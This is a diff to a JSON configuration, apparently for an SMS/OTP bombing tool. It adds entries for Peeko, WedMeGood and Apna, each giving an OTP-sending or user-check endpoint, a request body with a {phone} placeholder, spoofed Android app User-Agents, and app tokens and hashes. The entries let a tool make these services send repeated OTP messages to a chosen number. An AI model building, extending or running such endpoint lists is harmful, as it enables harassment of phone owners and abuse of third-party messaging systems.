@@ -161,5 +161,51 @@
     "method": "GET",
     "url": "https://www.muscleblaze.com/veronica/user/validate/whatsapp/9/{phone}/signup?plt=2&st=9",
     "referer": "https://www.muscleblaze.com/"
+  },
+  {
+    "name": "Peeko",
+    "cat": "sms",
+    "method": "POST",
+    "url": "https://api.peekonow.com/api/v1/auth/phone/send-otp",
+    "ctype": "application/json",
+    "body": "{\"phoneNumber\":\"+91{phone}\",\"applicationName\":\"PEEKO_MOBILE_APP\",\"deviceDetails\":\"android\",\"hash\":\"tGxIMX9afNa\"}",
+    "referer": "https://www.peekonow.com/",
+    "headers": {
+      "User-Agent": "okhttp/4.12.0",
+      "Accept-Encoding": "zstd, br, gzip"
+    }
+  },
+  {
+    "name": "WedMeGood",
+    "cat": "sms",
+    "method": "POST",
+    "url": "https://www.wedmegood.com/node/v1/check-user",
+    "ctype": "application/json; charset=UTF-8",
+    "body": "{\"contact\":\"{phone}\",\"name\":\"Vbb\",\"country_code\":\"+91\",\"whatsapp_opt_in\":1}",
+    "referer": "https://www.wedmegood.com/",
+    "headers": {
+      "source": "2",
+      "token": "20261228:23:20:00:719_6083107186b32a148af9cd6.35990909",
+      "app-version": "30.20.0",
+      "User-Agent": "WedMeGoodUserApp/30.20.0 (Android; Mobile)",
+      "x-wmg-app": "d7f2b8d91f0c4a12abf87219b5d7e341",
+      "Accept-Encoding": "gzip"
+    }
+  },
+  {
+    "name": "Apna",
+    "cat": "sms",
+    "method": "POST",
+    "url": "https://api.production.infra.apna.co/apna-auth-core/api/userprofile/v1/otp/",
+    "ctype": "application/json; charset=UTF-8",
+    "body": "{\"hash_type\":\"play_store\",\"phone_number\":\"91{phone}\",\"request_id\":\"CiPxx_1798455047503\",\"retries\":0}",
+    "referer": "https://apna.co/",
+    "headers": {
+      "User-Agent": "Android 16; A059P Nothing; com.apnatime 2026.23.12/1174",
+      "client-version": "v1174",
+      "client-session": "2",
+      "Accept": "application/json",
+      "Accept-Encoding": "gzip"
+    }
   }
 ]
